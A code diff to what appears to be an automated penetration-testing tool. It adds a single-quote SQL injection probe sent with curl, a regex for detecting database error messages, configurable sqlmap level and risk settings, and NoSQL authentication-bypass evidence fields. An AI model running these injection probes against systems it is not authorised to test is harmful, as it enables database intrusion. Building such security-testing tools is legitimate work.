@@ -633,8 +633,29 @@ def sqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
                 if _auth_bypass(status, _header(headers, "location"), body_text, juggle.error_markers):
                     juggle_confirmed = {"payload": value}
                     break
-    technique = intent.payload.get("technique") or "B"
-    argv = ["-u", url, "--batch", "--smart", "--level=1", "--risk=1", "--threads=1",
+    sql_error = None
+    if data:
+        fields = parse_qsl(data, keep_blank_values=True)
+        if fields:
+            probe_body = urlencode([(k, "'" if i == 0 else v) for i, (k, v) in enumerate(fields)])
+            err_h = out / "sqli-error.headers"
+            err_b = out / "sqli-error.body"
+            probe = ctx.run(Command(label="sqli_test", tool="curl",
+                                    argv=["-sS", "-k", "--max-time", "20", "-X", "POST", "-d", probe_body,
+                                          "-D", str(err_h), "-o", str(err_b), "-w", "%{http_code}", url],
+                                    targets=[host],
+                                    timeout=ctx.app.config.offensive.timeouts.get("sqli_test", 600)),
+                            out_dir=out)
+            if probe.status not in ("unavailable", "timeout", "cancelled", "scope") and probe.succeeded:
+                err_text = ctx.read_text(err_b, 512_000)
+                if re.search(r"SQLSTATE|syntax error|You have an error in your SQL syntax|MariaDB|MySQL|ORA-[0-9]+|PostgreSQL",
+                             err_text, re.I):
+                    sql_error = {"url": url,
+                                 "dbms": "mysql" if re.search(r"mariadb|mysql", err_text, re.I) else None}
+    technique = intent.payload.get("technique") or ctx.app.config.offensive.sqli.technique
+    level = ctx.app.config.offensive.sqli.level
+    risk = ctx.app.config.offensive.sqli.risk
+    argv = ["-u", url, "--batch", f"--level={level}", f"--risk={risk}", "--threads=1",
             "--timeout=10", "--retries=1", f"--technique={technique}", "--output-dir", str(out / "sqlmap")]
     cookie = _cookie(ctx, host)
     if cookie:
@@ -675,6 +696,9 @@ def sqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
     else:
         result.summary = f"no SQL injection confirmed on {url}"
         result.limitations.append("a bounded sqlmap run cannot prove absence of injection")
+    if sql_error and not vulnerable:
+        result.facts.append(IntentFact("sqli.error_disclosed", sql_error, "sqli_test"))
+        result.summary = f"SQL error disclosed on {url} (likely error-based SQLi; sqlmap did not confirm)"
     if juggle_confirmed is not None:
         result.assets.append(AssetCandidate("vulnerability", f"type_juggling:{url}", {
             "type": "type_juggling", "url": url, "parameter": "password",
@@ -1199,7 +1223,8 @@ def nosqli_test(intent: Intent, ctx: ToolContext) -> ToolOutcome:
         outcome.artifacts = {"vulnerable": True, "parameter": username_field, "hashes": len(hashes)}
         return outcome
     value = {"type": "nosql_injection", "url": url, "parameter": username_field,
-             "severity": "high", "evidence": f"authentication bypassed with payload {confirmed['payload']!r}"}
+             "data": intent.payload.get("data") or "", "severity": "high",
+             "evidence": f"authentication bypassed with payload {confirmed['payload']!r}"}
     outcome = result
     outcome.status = "ok"
     outcome.sensitive = True
